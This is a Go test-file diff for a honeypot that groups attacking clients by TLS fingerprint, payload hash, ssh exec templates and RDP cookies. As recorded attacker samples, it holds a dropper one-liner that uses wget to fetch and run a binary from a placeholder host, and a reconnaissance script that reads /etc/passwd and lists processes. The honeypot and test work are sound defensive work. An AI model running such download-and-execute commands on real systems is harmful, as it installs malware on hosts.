@@ -1,16 +1,25 @@
 package core
 
 import (
+	"crypto/sha256"
+	"crypto/tls"
+	"crypto/x509"
+	"encoding/hex"
+	"errors"
 	"fmt"
+	"math/rand/v2"
 	"net"
 	"net/http"
 	"net/http/httptest"
+	"os"
 	"slices"
 	"strings"
 	"testing"
 	"time"
 
 	"golang.org/x/crypto/ssh"
+
+	"labrea/internal/proto"
 )
 
 // clusterOfID is the cluster_id adversary id's events carry now.
@@ -109,13 +118,63 @@ func TestClusterFPRule(t *testing.T) {
 	if c := viewOf(t, tr, y.ID); c.ClusterID != x.ID || !slices.Contains(c.ClusterRules, "fp") {
 		t.Fatalf("same client from one /24: %+v", c)
 	}
+	// P3-16 (d): another User-Agent on the same TLS client from one /24 no longer stays apart; the
+	// ja4 rule joins it (TestClusterJA4Rule), not the fp rule.
+	if c := viewOf(t, tr, z.ID); c.ClusterID != x.ID || !slices.Contains(c.ClusterRules, "ja4") {
+		t.Fatalf("same TLS client, another User-Agent, from one /24: %+v", c)
+	}
+	for _, o := range []*Adversary{w, v} {
+		if viewOf(t, tr, o.ID).ClusterID == x.ID {
+			t.Fatalf("%s linked", o.first)
+		}
+	}
+	if l := buf.events("cluster_link"); len(l) != 2 || l[0]["rule"] != "fp" || l[1]["rule"] != "ja4" {
+		t.Fatalf("links %v", l)
+	}
+}
+
+// TestClusterJA4Rule: one TLS client from one /24 within an hour joins whatever its User-Agent and
+// whether it sends a server name (the SNI flag of its JA4); another /24, another JA4 or a later hour
+// does not. An address the ip rule found shared does not join by its JA4 either.
+func TestClusterJA4Rule(t *testing.T) {
+	tr, buf, clk := trackTracker(t)
+	const sni, bare, other = "t13d1516h2_8daaf6152771_02713d6af862", "t13i1516h2_8daaf6152771_02713d6af862", "t13d1516h2_8daaf6152771_b1ff8ab2d16f"
+	x, _ := tr.Resolve(nil, "tls:"+sni+"|ua:Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:128.0) Gecko/20100101 Firefox/128.0|198.51.100.137")
+	clk.add(time.Second)
+	y, _ := tr.Resolve(nil, "tls:"+bare+"|ua:Mozilla/5.0 zgrab/0.x|198.51.100.140")
+	z, _ := tr.Resolve(nil, "tls:"+sni+"|ua:Mozilla/5.0 zgrab/0.x|203.0.113.140")
+	w, _ := tr.Resolve(nil, "tls:"+other+"|ua:Mozilla/5.0 zgrab/0.x|198.51.100.141")
+	clk.add(61 * time.Minute)
+	v, _ := tr.Resolve(nil, "tls:"+sni+"|ua:Mozilla/5.0 zgrab/0.x|198.51.100.142")
+	if c := viewOf(t, tr, y.ID); c.ClusterID != x.ID || fmt.Sprint(c.ClusterRules) != "[ja4]" {
+		t.Fatalf("one TLS client, another User-Agent and no server name, from one /24: %+v", c)
+	}
 	for _, o := range []*Adversary{z, w, v} {
 		if viewOf(t, tr, o.ID).ClusterID == x.ID {
 			t.Fatalf("%s linked", o.first)
 		}
 	}
-	if l := buf.events("cluster_link"); len(l) != 1 || l[0]["rule"] != "fp" {
+	if l := buf.events("cluster_link"); len(l) != 1 || l[0]["rule"] != "ja4" {
 		t.Fatalf("links %v", l)
+	}
+
+	// the shared-address guard: 192.0.2.20 shows 7 TLS clients, so a client of p's JA4 from it
+	// (another User-Agent) does not join p, which came from 192.0.2.10 in the same /24
+	tr2, _, clk2 := trackTracker(t)
+	p, _ := tr2.Resolve(nil, "tls:"+sni+"|ua:ToolA/1.0|192.0.2.10")
+	for i := range ipSharedJA4 + 1 {
+		clk2.add(time.Second)
+		tr2.Resolve(nil, fmt.Sprintf("tls:t13d1516h2_%012d_000000000000|ua:Mozilla/5.0|192.0.2.20", i))
+	}
+	clk2.add(time.Second)
+	q, _ := tr2.Resolve(nil, "tls:"+sni+"|ua:ToolB/2.0|192.0.2.20")
+	if viewOf(t, tr2, q.ID).ClusterID == viewOf(t, tr2, p.ID).ClusterID {
+		t.Fatal("a shared address joined by its JA4")
+	}
+	clk2.add(time.Second)
+	r, _ := tr2.Resolve(nil, "tls:"+sni+"|ua:ToolC/3.0|192.0.2.30")
+	if viewOf(t, tr2, r.ID).ClusterID != viewOf(t, tr2, p.ID).ClusterID {
+		t.Fatal("an address that is not shared did not join by its JA4")
 	}
 }
 
@@ -509,6 +568,330 @@ func TestClusterTemplateFromRequests(t *testing.T) {
 	a, b := reqs[0]["adversary"].(string), reqs[1]["adversary"].(string)
 	if a == b || reqs[1]["cluster_id"] != a || !slices.Contains(viewOf(t, s.T, b).ClusterRules, "tpl") {
 		t.Fatalf("not one cluster: %v", reqs[1])
+	}
+}
+
+// trackViteURI is one of the Vite bot's recorded requests (internal/vite/testdata/payloads-20261224).
+func trackViteURI(t *testing.T, name string) string {
+	t.Helper()
+	b, err := os.ReadFile("../vite/testdata/payloads-20261224/" + name)
+	if err != nil {
+		t.Fatal(err)
+	}
+	return strings.TrimSpace(string(b))
+}
+
+// trackRandText is n characters drawn from alphabet, from a fixed seed.
+func trackRandText(seed uint64, alphabet string, n int) string {
+	r := rand.New(rand.NewPCG(seed, seed))
+	b := make([]byte, n)
+	for i := range b {
+		b[i] = alphabet[r.IntN(len(alphabet))]
+	}
+	return string(b)
+}
+
+// TestPayloadSum: a request whose target or body holds an encoded run of 512 characters or more
+// with a high entropy has a payload sum: the SHA-256 of its exact target, a newline and its body.
+// A short or repetitive run, or one past the scan limit, has none.
+func TestPayloadSum(t *testing.T) {
+	u1, u2 := trackViteURI(t, "1.uri"), trackViteURI(t, "2.uri")
+	s1 := payloadSum(u1, nil)
+	if want := sha256.Sum256([]byte(u1 + "\n")); s1 != hex.EncodeToString(want[:]) {
+		t.Fatalf("1.uri: %q", s1)
+	}
+	if s2 := payloadSum(u2, nil); s2 == "" || s2 == s1 || payloadSum(u1, nil) != s1 {
+		t.Fatalf("2.uri: %q", s2)
+	}
+	const b64 = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"
+	run := trackRandText(1, b64, payloadRunMin)
+	hexRun := trackRandText(2, "0123456789abcdef", payloadRunMin)
+	for _, c := range []struct {
+		why, target, body string
+		want              bool
+	}{
+		{"a base64 run", "/x?" + run, "", true},
+		{"one character short", "/x?" + run[:payloadRunMin-1], "", false},
+		{"hex: 4 bits a character", "/x?" + hexRun, "", true},
+		{"long, but no entropy", "/x?" + strings.Repeat("A", 4096), "", false},
+		{"2 bits a character", "/x?" + strings.Repeat("abcd", 512), "", false},
+		{"in the body", "/upload", "data=" + run, true},
+		{"past the scan limit", "/upload", strings.Repeat(" ", payloadScanMax) + run, false},
+		{"percent-encoding keeps the run", "/x?" + run[:300] + "%22" + run[300:], "", true},
+		{"a broken run", "/x?" + run[:300] + "(" + run[300:], "", false},
+		{"two short runs", "/@id/x.js?import&t=" + trackRandText(3, b64, 400), "x=" + run[:400], false},
+	} {
+		if got := payloadSum(c.target, []byte(c.body)) != ""; got != c.want {
+			t.Errorf("%s: %v, want %v", c.why, got, c.want)
+		}
+	}
+}
+
+// TestClusterPayloadRule: one request sent byte for byte from two networks far apart joins them by
+// its payload sum (the payload rule), which the template rule's AS or /16 scope would not; another
+// payload does not. The sum is an observable (payload_sha256) of each adversary that sent it.
+func TestClusterPayloadRule(t *testing.T) {
+	tr, buf, clk := trackTracker(t)
+	tr.IOC, _ = LoadIOCs("", nil)
+	s := &Server{T: tr}
+	u1, u2 := trackViteURI(t, "1.uri"), trackViteURI(t, "2.uri")
+	send := func(ip, uri string) string {
+		clk.add(time.Second)
+		a, _ := tr.Resolve(nil, "vite-dev-server|"+ip)
+		s.tplSignal(a, ip, "GET", uri, nil, 0)
+		return a.ID
+	}
+	x := send("198.51.100.7", u1)
+	y := send("203.0.113.9", u1)
+	z := send("192.0.2.10", u2)
+	if c := viewOf(t, tr, y); c.ClusterID != x || fmt.Sprint(c.ClusterRules) != "[payload]" {
+		t.Fatalf("one payload from two networks: %+v", c)
+	}
+	if viewOf(t, tr, z).ClusterID == x {
+		t.Fatal("another payload joined")
+	}
+	if l := buf.events("cluster_link"); len(l) != 1 || l[0]["rule"] != "payload" {
+		t.Fatalf("links %v", l)
+	}
+	sum := payloadSum(u1, nil)
+	tr.IOC.mu.Lock()
+	o := tr.IOC.obs["payload_sha256\x00"+sum]
+	n := tr.IOC.n["payload_sha256"]
+	tr.IOC.mu.Unlock()
+	if o == nil || n != 2 || !slices.Contains(o.Advs, x) || !slices.Contains(o.Advs, y) || o.Count != 2 {
+		t.Fatalf("observable %+v, %d of the kind", o, n)
+	}
+	var iocs int
+	for _, e := range buf.events("ioc") {
+		if e["kind"] == "payload_sha256" {
+			iocs++
+		}
+	}
+	if iocs != 3 {
+		t.Fatalf("%d payload_sha256 ioc events", iocs)
+	}
+	// past the window it links no more
+	clk.add(25 * time.Hour)
+	if w := send("192.0.2.200", u1); viewOf(t, tr, w).ClusterID == x {
+		t.Fatal("joined past the window")
+	}
+}
+
+// TestClusterPayloadFromVite: the Vite bot's exploit request, sent by two clients far apart, joins
+// them through the Vite plug-in's own request path.
+func TestClusterPayloadFromVite(t *testing.T) {
+	s, _ := trackServer(t)
+	s.T.IOC, _ = LoadIOCs("", s.P)
+	u := trackViteURI(t, "1.uri")
+	var ids []string
+	for _, ip := range []string{"198.51.100.7", "203.0.113.9"} {
+		req, err := http.NewRequest("GET", u, nil)
+		if err != nil {
+			t.Fatal(err)
+		}
+		req.RemoteAddr = ip + ":40000"
+		_, a, err := s.serviceStep(s.service("vite"), req)
+		if err != nil {
+			t.Fatal(err)
+		}
+		ids = append(ids, s.T.Root(a).ID)
+	}
+	if c := viewOf(t, s.T, ids[1]); c.ClusterID != ids[0] || !slices.Contains(c.ClusterRules, "payload") {
+		t.Fatalf("one exploit from two networks: %+v", c)
+	}
+	if s.T.IOC.n["payload_sha256"] != 1 {
+		t.Fatalf("%d payload_sha256 observables", s.T.IOC.n["payload_sha256"])
+	}
+}
+
+// trackScript is a made-up host check script of more than 1 KiB, as one tool runs it over ssh exec.
+var trackScript = func() string {
+	var b strings.Builder
+	for i, c := range []string{"uname -a", "cat /proc/uptime", "cat /proc/sys/kernel/osrelease", "cat /proc/sys/kernel/hostname",
+		"cat /proc/sys/kernel/random/boot_id", "cat /proc/self/status", "ls -l /proc/1/exe", "cat /etc/debian_version", "nproc",
+		"free -m", "df -h /", "id", "whoami", "hostname", "uptime", "cat /etc/os-release", "ls -la /root", "ps aux", "ss -tlnp",
+		"ip a", "cat /etc/passwd", "lscpu", "stat /bin/sh", "which docker", "crontab -l"} {
+		fmt.Fprintf(&b, "%s >/dev/null 2>&1; echo __CHK_%d_$?__; ", c, i+1)
+	}
+	return b.String()
+}()
+
+// TestClusterExecRule: an ssh exec command's template links within the client's /16 (no AS table);
+// a script of 1 KiB or more links in any network. A command from an address that is not the
+// client's links nothing.
+func TestClusterExecRule(t *testing.T) {
+	if len(trackScript) < execGlobalMin {
+		t.Fatalf("the script is %d bytes", len(trackScript))
+	}
+	tr, buf, clk := trackTracker(t)
+	s := &Server{T: tr}
+	run := func(ip, peer, cmd string) string {
+		clk.add(time.Second)
+		a, _ := tr.Resolve(nil, "ssh|"+ip)
+		s.execSignal(a, peer, cmd)
+		return a.ID
+	}
+	const oneLiner = "cd /tmp && wget -q http://192.0.2.1/bins/x86 -O .x && chmod 755 .x && ./.x ssh.exec; rm -f .x"
+	a := run("198.51.100.7", "198.51.100.7:40000", trackScript)
+	b := run("203.0.113.9", "203.0.113.9:40001", trackScript)
+	c := run("192.0.2.10", "192.0.2.10:40002", oneLiner)
+	d := run("203.0.113.50", "203.0.113.50:40003", oneLiner)
+	e := run("192.0.2.77", "192.0.2.77:40004", oneLiner)
+	f := run("198.51.100.20", "10.20.1.10:22", trackScript)
+	if v := viewOf(t, tr, b); v.ClusterID != a || fmt.Sprint(v.ClusterRules) != "[tpl]" {
+		t.Fatalf("one script from two networks: %+v", v)
+	}
+	if viewOf(t, tr, d).ClusterID == c || viewOf(t, tr, e).ClusterID != c {
+		t.Fatal("a one-liner must link within its /16 only")
+	}
+	if viewOf(t, tr, f).ClusterID == a {
+		t.Fatal("an internal address linked")
+	}
+	if l := buf.events("cluster_link"); len(l) != 2 {
+		t.Fatalf("links %v", l)
+	}
+}
+
+// TestClusterExecFromSSH: an ssh exec of a script records its template: a later client in another
+// network that runs the same script joins the session's cluster.
+func TestClusterExecFromSSH(t *testing.T) {
+	s, _ := trackServer(t)
+	ln := netListen(t)
+	go s.ServeSSH(ln, "bwp-db01")
+	web, _ := s.T.Resolve(nil, "fp|192.0.2.95")
+	cl, err := ssh.Dial("tcp", ln.Addr().String(), &ssh.ClientConfig{User: "bwpadmin", Auth: []ssh.AuthMethod{ssh.Password(s.T.Issue(web, "ssh", "bwpadmin@bwp-db01"))},
+		HostKeyCallback: ssh.InsecureIgnoreHostKey(), Timeout: 5 * time.Second})
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer cl.Close()
+	se, err := cl.NewSession()
+	if err != nil {
+		t.Fatal(err)
+	}
+	se.Run(trackScript) // its exit status does not matter
+	b, _ := s.T.Resolve(nil, "ssh|203.0.113.9")
+	s.execSignal(b, "203.0.113.9:40000", trackScript)
+	if v := viewOf(t, s.T, b.ID); v.ClusterID != s.T.Root(web).ID || !slices.Contains(v.ClusterRules, "tpl") {
+		t.Fatalf("the same script elsewhere: %+v", v)
+	}
+}
+
+// TestClusterRDPRule: an RDP client (cookie, requested protocols, JA4) links within its /32 here (no
+// AS table; IPv6 /48 networks of one /32) when its cookie is rare, only within its /48 when the
+// cookie is a common account name, and within one AS when the feed has an AS table. A rare cookie
+// and its client's JA4 are observables; a common cookie's are not.
+func TestClusterRDPRule(t *testing.T) {
+	const j1, j2, j3 = "t10i410400_0a1b2c3d4e5f_6a7b8c9d0e1f", "t13i100800_1b2c3d4e5f6a_7b8c9d0e1f2a", "t12i200700_2c3d4e5f6a7b_8c9d0e1f2a3b"
+	tr, buf, clk := trackTracker(t)
+	tr.IOC, _ = LoadIOCs("", nil)
+	try := func(tr *Tracker, ip, cookie string, protocols uint32, ja4 string) string {
+		clk.add(time.Second)
+		a, _ := tr.Resolve(nil, "rdp|"+ip)
+		(&Server{T: tr}).rdpSignal(a, ip, cookie, protocols, ja4)
+		return a.ID
+	}
+	a := try(tr, "2001:db8:1::7", "scanbot", 3, j1)
+	b := try(tr, "2001:db8:2::7", "scanbot", 3, j1)   // another /48 of the /32: a rare cookie joins
+	c := try(tr, "2001:db8:3::7", "scanbot", 3, j2)   // another JA4
+	d := try(tr, "2001:db8:4::7", "scanbot", 1, j1)   // other protocols
+	h := try(tr, "2001:db8:7::7", "scanbot", 3, "")   // no client hello
+	e := try(tr, "2001:db8:5::7", "Administr", 3, j3) // a common cookie
+	f := try(tr, "2001:db8:6::7", "Administr", 3, j3) // another /48: does not join
+	g := try(tr, "2001:db8:5::8", "Administr", 3, j3) // the same /48: joins
+	p := try(tr, "198.51.100.7", "scanbot", 3, j1)
+	q := try(tr, "203.0.113.9", "scanbot", 3, j1) // another /16 and no AS table: does not join
+	if v := viewOf(t, tr, b); v.ClusterID != a || fmt.Sprint(v.ClusterRules) != "[rdp]" {
+		t.Fatalf("a rare cookie from one /32: %+v", v)
+	}
+	for _, x := range []string{c, d, h} {
+		if viewOf(t, tr, x).ClusterID == a {
+			t.Fatalf("%s joined", x)
+		}
+	}
+	if viewOf(t, tr, f).ClusterID == e || viewOf(t, tr, g).ClusterID != e {
+		t.Fatal("a common cookie must join within its /48 only")
+	}
+	if viewOf(t, tr, q).ClusterID == p {
+		t.Fatal("joined across /16s with no AS table")
+	}
+	if l := buf.events("cluster_link"); len(l) != 2 {
+		t.Fatalf("links %v", l)
+	}
+	tr.IOC.mu.Lock()
+	ck, k1, k2, k3, common := tr.IOC.obs["rdp_cookie\x00scanbot"], tr.IOC.obs["ja4\x00"+j1], tr.IOC.obs["ja4\x00"+j2], tr.IOC.obs["ja4\x00"+j3], tr.IOC.obs["rdp_cookie\x00Administr"]
+	tr.IOC.mu.Unlock()
+	if ck == nil || len(ck.Advs) != 6 || slices.Contains(ck.Advs, h) || k1 == nil || k2 == nil || k3 != nil || common != nil {
+		t.Fatalf("observables: cookie %+v, ja4 %v %v %v, common %v", ck, k1 != nil, k2 != nil, k3 != nil, common != nil)
+	}
+
+	tr2, _, _ := trackTracker(t)
+	tr2.IOC, _ = LoadIOCs("", nil)
+	asn, err := parseASN(strings.NewReader("198.51.100.0\t198.51.100.255\t64500\tZZ\tEXAMPLE-NET\n203.0.113.0\t203.0.113.255\t64500\tZZ\tEXAMPLE-NET\n"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	tr2.IOC.ASN = asn
+	p2, q2 := try(tr2, "198.51.100.7", "scanbot", 3, j1), try(tr2, "203.0.113.9", "scanbot", 3, j1)
+	if viewOf(t, tr2, q2).ClusterID != viewOf(t, tr2, p2).ClusterID {
+		t.Fatal("a rare cookie did not join within one AS")
+	}
+}
+
+// trackRDP dials an RDP listener of s, sends the X.224 request with cookie and protocols, reads
+// the Connection Confirm and gives the connection to step.
+func trackRDP(t *testing.T, s *Server, cookie string, protocols uint32, step func(c net.Conn)) {
+	t.Helper()
+	ln := netListen(t)
+	go s.ServeRDP(ln, s.P.RDPTLS)
+	c, err := net.Dial("tcp", ln.Addr().String())
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer c.Close()
+	c.SetDeadline(time.Now().Add(10 * time.Second))
+	c.Write(proto.X224Request(cookie, protocols))
+	if _, err := readTPKT(c); err != nil {
+		t.Fatal(err)
+	}
+	step(c)
+}
+
+// TestClusterRDPFromListener: the RDP listener records the rdp signal and the rare cookie's
+// observables at its TLS step, both when the handshake works and when it fails after the hello.
+func TestClusterRDPFromListener(t *testing.T) {
+	for _, fail := range []bool{false, true} {
+		s, buf := trackServer(t)
+		s.T.IOC, _ = LoadIOCs("", s.P)
+		trackRDP(t, s, "k.haddad", 3, func(c net.Conn) {
+			cfg := &tls.Config{InsecureSkipVerify: true}
+			if fail { // the client refuses the certificate after its hello: tls_failed
+				cfg.VerifyPeerCertificate = func([][]byte, [][]*x509.Certificate) error { return errors.New("refused") }
+			}
+			tls.Client(c, cfg).Handshake()
+		})
+		var ja4 string
+		for end := time.Now().Add(5 * time.Second); ja4 == ""; time.Sleep(10 * time.Millisecond) {
+			if time.Now().After(end) {
+				t.Fatalf("fail %v: no rdp TLS event", fail)
+			}
+			for _, e := range buf.events("listener") {
+				if e["service"] == "rdp" && (!fail && e["phase"] == "tls" || fail && e["result"] == "tls_failed") {
+					ja4, _ = e["ja4"].(string)
+				}
+			}
+		}
+		client := "k.haddad\x003\x00" + ja4
+		key := "rdp\x00" + Hash(client)[:32] + "|" + s.T.scope("127.0.0.1")
+		s.T.mu.Lock()
+		_, sig := s.T.sigs[key]
+		s.T.mu.Unlock()
+		s.T.IOC.mu.Lock()
+		ck, j := s.T.IOC.obs["rdp_cookie\x00k.haddad"], s.T.IOC.obs["ja4\x00"+ja4]
+		s.T.IOC.mu.Unlock()
+		if !sig || ck == nil || j == nil {
+			t.Fatalf("fail %v: signal %v, cookie %v, ja4 %v", fail, sig, ck != nil, j != nil)
+		}
 	}
 }
 
